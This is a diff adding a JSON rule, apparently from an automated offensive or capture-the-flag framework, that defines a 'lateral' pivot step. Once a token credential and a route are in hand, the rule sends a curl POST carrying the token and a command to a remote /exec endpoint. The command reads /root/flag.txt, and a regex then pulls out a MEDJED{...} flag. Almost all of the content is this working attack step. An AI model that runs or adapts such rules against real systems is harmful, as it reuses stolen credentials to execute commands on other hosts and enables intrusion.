@@ -1,0 +1,49 @@
+{
+  "id": "DD-LAT-FLAG-PIVOT-001",
+  "name": "read the victim flag through the token-gated pivot",
+  "phase": "lateral",
+  "severity": "critical",
+  "tags": [
+    "lateral",
+    "flag",
+    "token",
+    "pivot"
+  ],
+  "oracle": "stdout contains a MEDJED{...} proof marker on its own line, returned through the parent session",
+  "references": [],
+  "when": {
+    "all": [
+      {
+        "fact": "credential.kind",
+        "op": "eq",
+        "value": "token"
+      },
+      {
+        "fact": "route.proven",
+        "op": "eq",
+        "value": true
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-pivot",
+      "kind": "lateral",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "curl -sS --max-time 10 -X POST -H 'Content-Type: application/json' -d '{\"token\":\"{credential.value}\",\"cmd\":\"find /root/flag.txt -exec cat {} \\\\;\"}' http://{credential.target_host}:{credential.target_port}/exec",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "flag",
+      "from": "stdout",
+      "regex": "(?m)^(?P<flag>MEDJED\\{[^}]*\\})\\s*$"
+    }
+  ],
+  "emit": {},
+  "node": null
+}
